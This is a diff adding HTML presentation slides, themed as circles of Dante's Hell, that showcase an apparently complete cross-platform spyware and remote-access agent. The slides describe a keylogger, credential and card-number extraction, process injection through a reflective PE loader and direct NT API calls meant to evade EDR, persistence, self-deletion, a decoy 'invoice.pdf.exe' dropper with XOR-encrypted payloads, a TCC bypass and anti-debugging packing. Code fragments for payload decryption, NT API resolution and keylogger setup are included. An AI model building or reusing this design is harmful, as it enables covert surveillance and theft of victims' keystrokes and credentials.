+        <p class="text-[10.5px] text-red-200 leading-tight">
+          Fusion dynamique sub-strings ➔ Notification UI <code class="text-red-400 font-bold">intelligenceUpdated</code>
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 MOTEURS D'EXTRACTION LIVRÉS (~1500 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Moteurs d'Intelligence &amp; Modèles Regex (~1500 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">IntelAnalysisService.cpp</code> : Singleton d'analyse, dispatching des paquets &amp; historique</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">Luhn Validator (`Analysis.cpp`)</code> : Validation mathématique modulo 10 pour numéros de cartes</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">Phone Filter Engine</code> : Élimination stricte des faux-positifs (timestamps, adresses IP, dates)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">Password Sequence Detector</code> : Heuristique sur les formulaires de connexion Web/OS</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Backspace Reconstitution</code> : Algorithme de pile reconstituant le texte édité en temps réel</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Algorithme de Luhn &amp; Backspace Reconstitution</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">server/src/services/Analysis.cpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Luhn Algorithm snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Validation Somme de Contrôle Luhn</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>bool validateLuhn(const std::string&amp; number) {
+    int sum = 0; bool alternate = false;
+    for (int i = number.length() - 1; i &gt;= 0; --i) {
+        int n = number[i] - '0';
+        if (alternate) { n *= 2; if (n &gt; 9) n -= 9; }
+        sum += n; alternate = !alternate;
+    }
+    return (sum % 10 == 0);
+}</code></pre>
+        </div>
+
+        <!-- Backspace Reconstitution snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Reconstitution Keystroke (`filterBackspaces`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>std::string filterBackspaces(const std::string&amp; input) {
+    std::string result;
+    for (char c : input) {
+        if (c == '\b' || c == 0x7F) { if (!result.empty()) result.pop_back(); }
+        else { result.push_back(c); }
+    }
+    return result;
+}</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités (analysis_test)</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. Luhn Algorithm Validation</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. Regex Extraction Engines</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. Backspace Filtering</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. Chronological Keystroke Recon</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. Substring Deduplication &amp; Signal Dispatch</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 12 : CERCLE 7 — LA VIOLENCE (CROSS-PLATFORM ABSTRACTION & SUBSYSTEMS) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 7 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 7 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle7.png" alt="7ème Cercle La Violence" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="cpu" class="w-7 h-7 text-primary animate-pulse"></i> 7ème Cercle — La Violence (Cross-Platform Abstraction &amp; Subsystems)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Abstractions Système Multi-OS &amp; Dispatch Préprocesseur (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_7 :: VIOLENCE_CROSS_PLATFORM
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 7 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 7
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Assurer une **portabilité et un découplage total multiplateforme** (macOS, Windows, Linux) à travers des interfaces unifiées C++17 et des dispatches conditionnels au préprocesseur (<code class="text-primary font-mono font-bold">#ifdef __APPLE__</code>, <code class="text-primary font-mono font-bold">#ifdef _WIN32</code>, <code class="text-primary font-mono font-bold">#ifdef __linux__</code>). Encapsuler les appels système natifs sans fuite d'implémentation : Keylogger (`CGEventTap` / `WH_KEYBOARD_LL` / `evdev`), Process Profiler (`libproc` / `Toolhelp32` / `procfs`), Injection (`DYLD_INSERT` / `NtAllocateVirtualMemory` &amp; Reflective Loader) et Auto-suppression discrète.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DE L'ARCHITECTURE CROSS-PLATFORM (PLATFORM DISPATCH) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="layers" class="w-5 h-5 text-primary animate-pulse"></i> Schéma d'Abstraction Cross-Platform &amp; Dispatch Native OS
+    </h3>
+    
+    <!-- Visual Cross-Platform Dispatch Grid -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-3.5 text-center font-mono mt-3">
+      
+      <div class="p-3.5 rounded-xl bg-[rgba(0,229,255,0.12)] border-2 border-[rgba(0,229,255,0.45)] shadow-[0_0_15px_rgba(0,229,255,0.2)]">
+        <i data-lucide="apple" class="w-6 h-6 text-accent mx-auto mb-1.5"></i>
+        <div class="font-bold text-accent text-xs md:text-sm mb-1">1. macOS Subsystems</div>
+        <p class="text-[11px] text-[#a0e2f5] leading-tight">
+          <code class="text-accent font-bold">CGEventTap</code> (Keylog), <code class="text-accent font-bold">libproc</code> (Process), <code class="text-accent font-bold">DYLD_INSERT</code> &amp; <code class="text-white font-bold">launchd plist</code> persistance.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(0,255,65,0.12)] border-2 border-[rgba(0,255,65,0.45)] shadow-[0_0_15px_rgba(0,255,65,0.2)]">
+        <i data-lucide="monitor" class="w-6 h-6 text-primary mx-auto mb-1.5"></i>
+        <div class="font-bold text-white text-xs md:text-sm mb-1">2. Windows Subsystems</div>
+        <p class="text-[11px] text-[#b0e2b6] leading-tight">
+          <code class="text-primary font-bold">WH_KEYBOARD_LL</code>, <code class="text-primary font-bold">Toolhelp32</code>, <code class="text-white font-bold">NT API</code> (`NtCreateThreadEx`), Reflective PE Loader &amp; Registry `Run`.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(255,183,0,0.12)] border-2 border-[rgba(255,183,0,0.45)] shadow-[0_0_15px_rgba(255,183,0,0.2)]">
+        <i data-lucide="terminal" class="w-6 h-6 text-warn mx-auto mb-1.5"></i>
+        <div class="font-bold text-warn text-xs md:text-sm mb-1">3. Linux Subsystems</div>
+        <p class="text-[11px] text-[#f5e6a0] leading-tight">
+          <code class="text-warn font-bold">evdev /dev/input</code>, <code class="text-warn font-bold">/proc/[pid]/comm</code>, <code class="text-white font-bold">autostart .desktop</code> &amp; POSIX Sockets.
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 SOUS-SYSTÈMES LIVRÉS (~3200 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Abstractions Clé Multi-OS Complètement Implémentées (~3200 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">KeyLogger Cross-Impl</code> : Tri-implémentation native (CGEventTap / Hook Win32 / Polling evdev)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">ProcessProfiler Cross-Impl</code> : `libproc` (macOS), `Toolhelp32` (Win), `procfs` (Linux)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">NT API &amp; Reflective Loader</code> : Injections Directes ntdll (`NtAllocateVirtualMemory`) sans toucher le disque</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">Self-Delete Engine</code> : `fork()+unlink()` (POSIX) &amp; Script batch avec temporisation `ping` (Windows)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Persistence Engine</code> : Auto-démarrage launchd (macOS), Registry Run (Windows) &amp; autostart (Linux)</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Preprocessor Dispatch &amp; Keylogger Init</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">client/src/KeyLogger.cpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Preprocessor Headers snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Acheminement Préprocesseur Multi-OS</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>#ifdef __APPLE__
+#include &lt;Carbon/Carbon.h&gt;
+#elif defined(_WIN32)
+// Headers Windows Win32 API
+#elif defined(__linux__)
+#include &lt;linux/input.h&gt;
+#include &lt;poll.h&gt;
+#endif</code></pre>
+        </div>
+
+        <!-- Constructor Initialization snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Constructeur Conditionnel OS (`KeyLogger::KeyLogger`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>#ifdef __APPLE__
+    m_event_tap = nullptr; m_runloop = nullptr;
+#elif defined(_WIN32)
+    m_keyboard_hook = nullptr; m_hook_thread_id = 0;
+#elif defined(__linux__)
+    m_input_fd = -1; m_caps_active = false;
+#endif</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités Multi-OS</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. process_profiler_test</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. keylogger_test.cpp</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. self_delete_flag_tests</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. injected_persistence_macos</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. 3-Platform CI Matrix (MSVC/Clang/GCC)</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 13 : CERCLE 8 — LA TROMPERIE (STEALTH, INJECTION & EVASION) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 8 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 8 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle8.png" alt="8ème Cercle La Tromperie" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="eye-off" class="w-7 h-7 text-primary animate-pulse"></i> 8ème Cercle — La Tromperie (Stealth, Injection &amp; Evasion)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Techniques Furtives, Injections Mémoire &amp; Anti-Analyse (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_8 :: DECEPTION_STEALTH_EVASION
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 8 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 8
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Rendre l'agent et sa chaîne d'infection **totalement indétectables** par l'utilisateur et les EDRs. Déploiement du Wrapper Leurre <code class="text-primary font-mono font-bold">invoice.pdf.exe</code> (chiffrement XOR des payloads intégrés et ouverture simultanée d'un document PDF leurre), injection furtive Tier 1/2/3 sous Windows (<code class="text-accent font-mono">Reflective PE Loader</code> &amp; <code class="text-accent font-mono">NT API</code> direct) et macOS (<code class="text-accent font-mono">DYLD_INSERT_LIBRARIES</code> avec contournement TCC), couplé à un Packer PE Windows (LZ4+XOR, callbacks TLS et anti-débogage <code class="text-warn font-mono">rdtsc / PEB</code>).
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DE LA CHAÎNE D'INFECTION & INJECTION (STEALTH INFECTION FLOW) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="workflow" class="w-5 h-5 text-primary animate-pulse"></i> Schéma de la Chaîne d'Infection Leurre &amp; Injections Tier 1-3
+    </h3>
+    
+    <!-- Visual Stealth Flow Grid -->
+    <div class="grid grid-cols-1 md:grid-cols-4 gap-2.5 text-center font-mono mt-3">
+      
+      <div class="p-3 rounded-xl bg-[rgba(0,255,65,0.1)] border border-[rgba(0,255,65,0.4)]">
+        <i data-lucide="file-text" class="w-5 h-5 text-primary mx-auto mb-1"></i>
+        <div class="font-bold text-white text-xs mb-1">1. Dropper Leurre</div>
+        <p class="text-[10.5px] text-[#b0e2b6] leading-tight">
+          <code class="text-primary font-bold">invoice.pdf.exe</code> ➔ Déchiffrement XOR dans AppData/Edge ➔ Ouverture PDF leurre
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(0,229,255,0.1)] border border-[rgba(0,229,255,0.4)]">
+        <i data-lucide="syringe" class="w-5 h-5 text-accent mx-auto mb-1"></i>
+        <div class="font-bold text-accent text-xs mb-1">2. Injection macOS</div>
+        <p class="text-[10.5px] text-[#a0e2f5] leading-tight">
+          <code class="text-accent font-bold">MachInjector</code> ➔ Scans TCC Entitlements ➔ Injection <code class="text-white font-bold">DYLD_INSERT</code>
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(255,183,0,0.1)] border border-[rgba(255,183,0,0.4)]">
+        <i data-lucide="shield-alert" class="w-5 h-5 text-warn mx-auto mb-1"></i>
+        <div class="font-bold text-warn text-xs mb-1">3. Windows NT API</div>
+        <p class="text-[10.5px] text-[#f5e6a0] leading-tight">
+          Calls directs <code class="text-warn font-bold">ntdll.dll</code> (`NtAllocateVirtualMemory`) ➔ Bypass Hooks EDR
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(168,85,247,0.1)] border border-[rgba(168,85,247,0.4)]">
+        <i data-lucide="lock" class="w-5 h-5 text-purple-400 mx-auto mb-1"></i>
+        <div class="font-bold text-purple-300 text-xs mb-1">4. Packer PE &amp; Anti-Debug</div>
+        <p class="text-[10.5px] text-purple-200 leading-tight">
+          Chiffrement LZ4+XOR ➔ Callbacks TLS ➔ Detection <code class="text-purple-400 font-bold">PEB BeingDebugged / rdtsc</code>
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 COMPOSANTS STEALTH LIVRÉS (~3800 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Sous-Systèmes d'Évasion &amp; Furtivité Complètement Audités (~3800 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">Wrapper Leurre invoice.pdf.exe</code> : Extraction furtive dans AppData/Edge avec ouverture PDF</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">Reflective PE Loader</code> : Chargeur PE Windows en mémoire sans écriture de DLL sur disque</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">NT API Direct Resolution</code> : Résolution dynamique ntdll.dll (`NtCreateThreadEx`) contournant les hooks</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">MachInjector &amp; TCC Scanner</code> : Scan d'entitlements TCC `/Applications` &amp; injection DYLD_INSERT</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Packer PE &amp; Anti-Debug</code> : Post-processeur LZ4+XOR, TLS Callbacks &amp; temporisation rdtsc / PEB</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Wrapper Embedded Payload &amp; NT API Calls</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">wrapper/src/main.cpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Wrapper XOR Payload snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Déchiffrement Payload Leurre (`agent_binary.h`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>void decryptPayload(unsigned char* data, size_t len, const unsigned char* key, size_t keyLen) {
+    for (size_t i = 0; i &lt; len; ++i) {
+        data[i] ^= key[i % keyLen];
+    }
+}</code></pre>
+        </div>
+
+        <!-- NT API Direct Invocation snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Invocation NT API Directe (`NtAllocateVirtualMemory`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>typedef NTSTATUS(NTAPI* pfnNtAllocateVirtualMemory)(
+    HANDLE ProcessHandle, PVOID* BaseAddress, ULONG_PTR ZeroBits,
+    PSIZE_T RegionSize, ULONG AllocationType, ULONG Protect
+);
+pfnNtAllocateVirtualMemory NtAlloc = (pfnNtAllocateVirtualMemory)
+    GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtAllocateVirtualMemory");</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
